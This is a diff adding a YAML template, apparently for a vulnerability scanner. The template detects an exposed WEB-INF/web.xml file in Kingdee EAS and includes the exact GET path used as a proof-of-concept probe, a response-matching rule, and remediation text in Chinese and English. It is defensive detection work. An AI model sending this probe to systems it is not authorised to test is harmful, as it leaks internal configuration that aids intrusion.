@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-kingdee-eas-webxml-fileread
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /easWebClient/deploy/client/ctrlhome/webapps/extweb/WEB-INF/web.xml
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: '直接读取客户端部署目录下未被容器屏蔽的 WEB-INF/web.xml'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      <?xml
+      web-app
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+Fingerprint: '金蝶EAS'
+Lang: [java]
+Tags: [fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶 EAS extweb 部署目录 WEB-INF/web.xml 泄露
+    Description: |
+      金蝶 EAS 客户端静态资源目录 /easWebClient/deploy/client/ctrlhome/webapps/extweb/ 下的 WEB-INF/web.xml 可被直接 HTTP 读取，泄露 Servlet/Filter 配置与内部组件路径。
+      判定依据：响应同时包含 <?xml 与 web-app 标签（web.xml 特征），非仅凭 200。
+      已知边界：仅覆盖该默认部署路径；中间件层已屏蔽 WEB-INF 访问时不命中。
+    Solution: |
+      在中间件层屏蔽静态目录下 WEB-INF 访问；删除不必要的部署产物。
+    AffectedProducts: 金蝶 EAS
+  en:
+    Name: Kingdee EAS extweb WEB-INF/web.xml Disclosure
+    Description: |
+      The WEB-INF/web.xml under the Kingdee EAS client static dir /easWebClient/deploy/client/ctrlhome/webapps/extweb/ can be fetched directly, leaking servlet/filter configuration and internal paths.
+      Detection: response containing both <?xml and web-app tags, not status-code-only.
+      Limits: default deployment path only; middleware shielding WEB-INF prevents the hit.
+    Solution: |
+      Block WEB-INF under static dirs at the middleware layer; remove unnecessary deploy artifacts.
+    AffectedProducts: Kingdee EAS
